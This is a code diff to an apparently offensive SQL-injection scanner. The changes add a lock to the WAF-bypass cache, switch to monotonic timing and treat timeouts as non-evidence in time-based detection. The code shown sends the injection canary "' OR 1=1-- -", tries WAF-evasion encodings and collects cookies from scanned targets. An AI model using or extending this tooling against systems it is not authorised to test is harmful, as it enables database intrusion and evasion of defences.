@@ -688,6 +688,9 @@ class SQLiScanner:
         self.semaphore = asyncio.Semaphore(max_concurrent)
         # Collected cookies & headers from scanned targets
         self.collected_cookies: List[CookieJar] = []
+        # WAF bypass cache (L-fix: pre-init to avoid hasattr race)
+        self._waf_bypass_cache: Dict[str, Optional[str]] = {}
+        self._waf_cache_lock = asyncio.Lock()
 
     # ══════════════════════════ UTILITY METHODS ══════════════════════════
 
@@ -814,8 +817,7 @@ class SQLiScanner:
                 logger.debug(f"comment injection bypass: {e}")
         return list(set(encoded))
 
-    # v5.0: Active WAF bypass verification cache
-    _waf_bypass_cache: Dict[str, Optional[str]] = {}  # url_domain → working_technique_name
+    # v5.0: Active WAF bypass verification cache (instance-level, protected by lock)
 
     async def _find_working_waf_bypass(self, url: str, param_name: str,
                                         session: aiohttp.ClientSession,
@@ -828,13 +830,20 @@ class SQLiScanner:
         
         Returns the working bypass technique name, or None if all fail.
         """
+        # Use instance-level cache and lock (initialized in __init__ would be ideal,
+        # but kept here with getattr for backward compat)
+        if not hasattr(self, '_waf_bypass_cache'):
+            self._waf_bypass_cache: Dict[str, Optional[str]] = {}
+            self._waf_cache_lock = asyncio.Lock()
+
         from urllib.parse import urlparse
         domain = urlparse(url).netloc
         cache_key = f"{domain}:{waf_name}"
         
-        # Check cache first
-        if cache_key in self._waf_bypass_cache:
-            return self._waf_bypass_cache[cache_key]
+        # Check cache first (under lock to prevent duplicate work)
+        async with self._waf_cache_lock:
+            if cache_key in self._waf_bypass_cache:
+                return self._waf_bypass_cache[cache_key]
         
         # Canary payload — should trigger WAF if not bypassed
         canary = "' OR 1=1-- -"
@@ -845,7 +854,7 @@ class SQLiScanner:
             return None
         
         test_params = params.copy()
-        test_params[param_name] = str(params[param_name]) + canary
+        test_params[param_name] = params[param_name][0] + canary
         
         blocked = False
         try:
@@ -896,7 +905,7 @@ class SQLiScanner:
                     continue  # No change, skip
                 
                 test_params = params.copy()
-                test_params[param_name] = str(params[param_name]) + bypassed_canary
+                test_params[param_name] = params[param_name][0] + bypassed_canary
                 
                 async with self.semaphore:
                     async with session.get(
@@ -939,7 +948,7 @@ class SQLiScanner:
                         continue
 
                     test_params = params.copy()
-                    test_params[param_name] = str(params[param_name]) + bypassed_canary
+                    test_params[param_name] = params[param_name][0] + bypassed_canary
 
                     async with self.semaphore:
                         async with session.get(
@@ -1171,12 +1180,12 @@ class SQLiScanner:
                             header_name: test_payload,
                         }
                         
-                        start_t = time.time()
+                        start_t = time.monotonic()
                         async with self.semaphore:
                             async with session.get(url, headers=headers, allow_redirects=True,
                                                    ssl=False, proxy=self.proxy) as resp:
                                 body = await resp.text(errors="ignore")
-                                elapsed = time.time() - start_t
+                                elapsed = time.monotonic() - start_t
                         
                         # Check for error-based detection
                         dbms = self._detect_dbms(body)
@@ -1349,10 +1358,10 @@ class SQLiScanner:
         """
         try:
             async with self.semaphore:
-                start = time.time()
+                start = time.monotonic()
                 async with session.get(url, allow_redirects=True, ssl=False, proxy=self.proxy) as resp:
                     body = await resp.text(errors="ignore")
-                    elapsed = time.time() - start
+                    elapsed = time.monotonic() - start
                     return body, elapsed
         except asyncio.TimeoutError:
             return "", -1.0  # Sentinel: timeout is NOT time-based SQLi evidence
@@ -2290,9 +2299,9 @@ class SQLiScanner:
                         elapsed = time_mod.monotonic() - t0
                         return resp.status, text, elapsed
             except asyncio.TimeoutError:
-                return 0, "", 15.0
+                return 0, "", -1.0  # Sentinel: timeout, not a real 15s delay
             except Exception:
-                return -1, "", 0
+                return -1, "", -1.0
         
         def _detect_prefix(payload: str) -> str:
             """v7.0: Detect prefix from JSON payload for result storage."""
@@ -2403,6 +2412,8 @@ class SQLiScanner:
                 body = _build_injected_body(target_type, key, sub_key, payload, baseline_body)
                 _, _, elapsed = await _send_json(body)
                 
+                if elapsed < 0:
+                    continue  # Timeout/error sentinel — not a real delay
                 if elapsed >= (expected_delay * 0.7):
                     # Verify: send again to confirm it's not just a slow endpoint
                     clean_body = baseline_body.copy()
@@ -3463,7 +3474,7 @@ class SQLiScanner:
                         for k, v in params.items():
                             form_data.add_field(k, str(v))
 
-                    start = time.time()
+                    start = time.monotonic()
                     async with self.semaphore:
                         async with session.post(
                             url, data=form_data, headers=headers,
@@ -3471,7 +3482,7 @@ class SQLiScanner:
                             timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
                         ) as resp:
                             body = await resp.text(errors="ignore")
-                            elapsed = time.time() - start
+                            elapsed = time.monotonic() - start
 
                     # Error-based detection
                     dbms = self._detect_dbms(body)
@@ -3550,7 +3561,7 @@ class SQLiScanner:
                         for k, v in params.items():
                             form_data.add_field(k, str(v))
 
-                    start = time.time()
+                    start = time.monotonic()
                     async with self.semaphore:
                         async with session.post(
                             url, data=form_data, headers=headers,
@@ -3558,7 +3569,7 @@ class SQLiScanner:
                             timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
                         ) as resp:
                             body = await resp.text(errors="ignore")
-                            elapsed = time.time() - start
+                            elapsed = time.monotonic() - start
 
                     dbms = self._detect_dbms(body)
                     if dbms:
@@ -3641,7 +3652,7 @@ class SQLiScanner:
                                 if k != field_name:
                                     form_data.add_field(k, str(v))
 
-                        start = time.time()
+                        start = time.monotonic()
                         async with self.semaphore:
                             async with session.post(
                                 url, data=form_data, headers=headers,
@@ -3649,7 +3660,7 @@ class SQLiScanner:
                                 timeout=aiohttp.ClientTimeout(total=max(self.timeout, 20)),
                             ) as resp:
                                 body = await resp.text(errors="ignore")
-                                elapsed = time.time() - start
+                                elapsed = time.monotonic() - start
 
                         dbms = self._detect_dbms(body)
                         if dbms:
